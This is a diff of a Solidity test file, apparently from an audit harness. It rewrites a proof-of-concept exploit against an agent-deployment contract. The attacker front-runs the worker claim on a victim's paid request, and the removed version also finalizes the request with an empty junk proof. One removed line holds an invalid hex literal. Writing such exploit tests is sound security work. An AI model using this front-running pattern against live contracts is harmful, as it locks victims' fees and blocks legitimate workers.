@@ -1,79 +1,87 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L14_r1 is ExhibitHarness {
-    address victimA;
-    address victimB;
-    address attacker;
-    address legitWorker;
-    uint256 constant COST = 1e18;
+    address internal constant VICTIM = address(0xCAFE);
+    address internal constant ATTACKER = address(0xB0B);
+    address internal constant USER1 = address(0x1234);
 
-    function _paidAgent(address user, bytes32 pid) private returns (bytes32 rid) {
-        mockToken.mint(user, 10 * COST);
-        vm.startPrank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
-        rid = blueprint.createAgentWithToken(pid, "cHJvcG9zYWw=", address(0), "https://server.crestal.network", address(mockToken));
-        vm.stopPrank();
-    }
+    uint256 internal constant COST = 100e18;
+    uint256 internal constant TOPUP = 1e18;
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        victimA = vm.addr(0xB0B1);
-        victimB = vm.addr(0xB0B2);
-        attacker = vm.addr(0xEVi1);
-        legitWorker = workerAddress;
+        _configurePayment();
 
-        // admin configures payment (real calls)
+        mockToken.mint(VICTIM, 1000e18);
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
+
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        bytes32 p1 = keccak256("project-1");
+        bytes32 p2 = keccak256("project-2");
+
+        _createAndClaimFirst(p1);
+
+        uint256 initialBal = mockToken.balanceOf(VICTIM);
+
+        vm.prank(VICTIM);
+        bytes32 req2 = blueprint.createAgentWithToken(
+            p2, "proposal-2", address(0), "server-2", address(mockToken)
+        );
+        assertEq(mockToken.balanceOf(VICTIM), initialBal - COST, "victim paid create cost");
+
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(p2, req2);
+
+        vm.prank(workerAddress);
+        bool okAfter = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, req2)
+        );
+        assertFalse(okAfter, "legitimate worker blocked after attacker claim");
+
+        vm.prank(VICTIM);
+        blueprint.userTopUp(address(mockToken), TOPUP);
+
+        assertEq(
+            blueprint.userTopUpMp(VICTIM, address(mockToken)),
+            TOPUP,
+            "create cost was not credited as refund"
+        );
+        assertEq(
+            mockToken.balanceOf(VICTIM),
+            initialBal - COST - TOPUP,
+            "create cost irreversibly consumed"
+        );
+
+        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(deployWorker, ATTACKER, "attacker owns stuck request");
+    }
+
+    function _configurePayment() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+    }
 
-        _victim(victimA);
-        _victim(victimB);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+    function _createAndClaimFirst(bytes32 p1) private {
+        vm.prank(USER1);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(p1, "proposal-1", "server-1");
 
-        bytes32 pidA = bytes32(uint256(0x1111));
-        bytes32 pidB = bytes32(uint256(0x2222));
-        bytes32 ridA = _paidAgent(victimA, pidA);
-        bytes32 ridB = _paidAgent(victimB, pidB);
-
-        // both victims paid the create-agent fee
-        assertEq(mockToken.balanceOf(victimA), 9 * COST, "victimA did not pay");
-        assertEq(mockToken.balanceOf(victimB), 9 * COST, "victimB did not pay");
-
-        // ---- probe BEFORE attack: legit worker claims a fresh request ----
-        bytes memory dataA = abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pidA, ridA);
-        vm.prank(legitWorker);
-        bool okBefore = _probe("legitWorkerClaimsFreshRequest", address(blueprint), dataA);
-        assertTrue(okBefore, "legit worker could not claim before attack");
-
-        // ---- attack: malicious worker claims request B and submits JUNK (empty) proof ----
-        vm.startPrank(attacker);
-        bool accepted = blueprint.submitDeploymentRequest(pidB, ridB);
-        assertTrue(accepted, "attacker claim failed");
-        // junk/empty proof: no content validation -> falsely finalizes the request
-        blueprint.submitProofOfDeployment(pidB, ridB, "");
-        vm.stopPrank();
-
-        // request B is now marked GeneratedProof with an EMPTY proof string
-        (BlueprintCore.DeploymentStatus memory st,) = blueprint.requestDeploymentStatus(ridB);
-        assertEq(uint256(st.status), 4, "junk proof did not finalize request"); // Status.GeneratedProof
-        assertEq(st.deployWorkerAddr, attacker, "worker not hijacked");
-        assertEq(bytes(blueprint.getDeploymentProof(ridB)).length, 0, "proof should be empty junk");
-
-        // ---- probe AFTER attack: legit worker tries to claim the still-fresh request B ----
-        bytes memory dataB = abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pidB, ridB);
-        vm.prank(legitWorker);
-        bool okAfter = _probe("legitWorkerClaimsFreshRequest", address(blueprint), dataB);
-        assertFalse(okAfter, "legit worker could still claim after junk-proof attack");
-
-        // victims paid but received no real deployment proof / service
-        assertEq(mockToken.balanceOf(victimA), 9 * COST);
-        assertEq(mockToken.balanceOf(victimB), 9 * COST);
-        assertTrue(attacker != address(0));
+        vm.prank(workerAddress);
+        bool okBefore = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, req1)
+        );
+        assertTrue(okBefore, "legitimate worker claim before attack");
     }
 }
